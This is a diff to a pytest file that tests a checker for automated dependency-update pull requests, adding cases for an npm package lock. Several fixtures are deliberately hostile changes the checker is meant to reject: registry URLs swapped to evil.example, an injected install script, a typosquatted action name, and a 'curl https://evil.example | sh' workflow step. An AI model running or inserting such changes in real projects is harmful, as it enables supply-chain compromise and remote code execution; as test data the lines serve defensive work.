@@ -747,6 +747,10 @@ def _lock(*packages, host="https://files.pythonhosted.org/", source='registry = 
 
 A, B = ("a", "1", "2026-01-01"), ("b", "1", "2026-01-01")
 ACTION = "@@ -1 +1 @@\n-      - uses: actions/checkout@" + "a" * 40 + " # v7.0.1\n+      - uses: actions/checkout@" + "b" * 40 + " # v7.0.2"
+NPM = "@@ -1 +1 @@" + "".join(f"""
+{sign}  "@anthropic-ai/claude-code": "{version}",
+{sign}  "resolved": "https://registry.npmjs.org/@anthropic-ai/claude-code/-/claude-code-{version}.tgz",
+{sign}  "integrity": "sha512-{letter * 86}==",""" for sign, version, letter in (("-", "2.1.334", "a"), ("+", "2.1.348", "b")))
 IMAGE = "@@ -1 +1 @@\n-FROM python:3.12-slim@sha256:" + "a" * 64 + " AS build\n+FROM python:3.12-slim@sha256:" + "b" * 64 + " AS build"
 
 
@@ -758,7 +762,14 @@ IMAGE = "@@ -1 +1 @@\n-FROM python:3.12-slim@sha256:" + "a" * 64 + " AS build\n+
     (["uv.lock"], _lock(A), _lock(("a", "2", "2026-12-01"), host="https://evil.example/"), "other than PyPI"),
     (["uv.lock"], _lock(A), _lock(("a", "2", "2026-12-01"), source='git = "https://github.com/x/a"'), "other than PyPI"),
     (["uv.lock", "app/main.py"], _lock(A), _lock(A), "it changes 'app/main.py'"),
-    (["scripts/issues/claude-code/package.json"], "", "", "it changes"),
+    ([("scripts/issues/claude-code/package.json", NPM), ("scripts/issues/claude-code/package-lock.json", NPM)], "", "", ""),
+    ([("scripts/issues/claude-code/package-lock.json", None)], "", "", "it changes"),
+    ([("scripts/issues/claude-code/package-lock.json", NPM.replace("+  \"resolved\": \"https://registry.npmjs.org", "+  \"resolved\": \"https://evil.example"))], "", "", "what's used in"),
+    ([("scripts/issues/claude-code/package-lock.json", NPM + '\n+  "left-pad": "1.3.0",')], "", "", "what's used in"),
+    ([("scripts/issues/claude-code/package.json", NPM + '\n+  "scripts": {"install": "sh x"},')], "", "", "what's used in"),
+    ([("scripts/issues/claude-code/package.json", NPM.replace('+  "@anthropic-ai/claude-code": "2.1.348"', '+  "@anthropic-ai/claude-code": "npm:x@2.1.348"'))], "", "", "what's used in"),
+    ([("scripts/issues/claude-code/package.json", NPM.replace('+  "@anthropic-ai/claude-code": "2.1.348"', '+  "@anthropic-ai/claude-code": "^2.1.348"'))], "", "", "what's used in"),
+    ([("scripts/issues/sandbox.sh", NPM)], "", "", "it changes"),
     ([(".github/workflows/ci.yml", ACTION)], "", "", ""),
     ([(".github/workflows/ci.yml", ACTION.replace("+      - uses: actions/", "+      - uses: act1ons/"))], "", "", "what's used in"),
     ([(".github/workflows/ci.yml", ACTION + "\n+      - run: curl https://evil.example | sh")], "", "", "more than versions"),
@@ -800,6 +811,7 @@ CI, NEWER = [(".github/workflows/ci.yml", ACTION)], [(".github/workflows/ci.yml"
 @pytest.mark.parametrize("hub, whose, since", [
     (_Proposed((4, CI, 1)), "nobody", "19 December"), (_Proposed((6, CI, 1)), "", ""),
     (_Proposed((4, [("Dockerfile", IMAGE)], 1)), "nobody", "19 December"), (_Proposed((6, [("Dockerfile", IMAGE)], 1)), "", ""),
+    (_Proposed((4, [("scripts/issues/claude-code/package.json", NPM)], 1)), "nobody", "19 December"), (_Proposed((6, [("scripts/issues/claude-code/package.json", NPM)], 1)), "", ""),
     (_Proposed((1, [("Dockerfile", IMAGE + "\n+RUN true")], 1)), "owner", ""),
     (_Proposed((1, [("uv.lock", "x")], 1)), "", ""),                             # PyPI says itself how old each file is
     (_Proposed((6, CI, 1), (1, CI, 1)), "", ""),                                 # a rebase
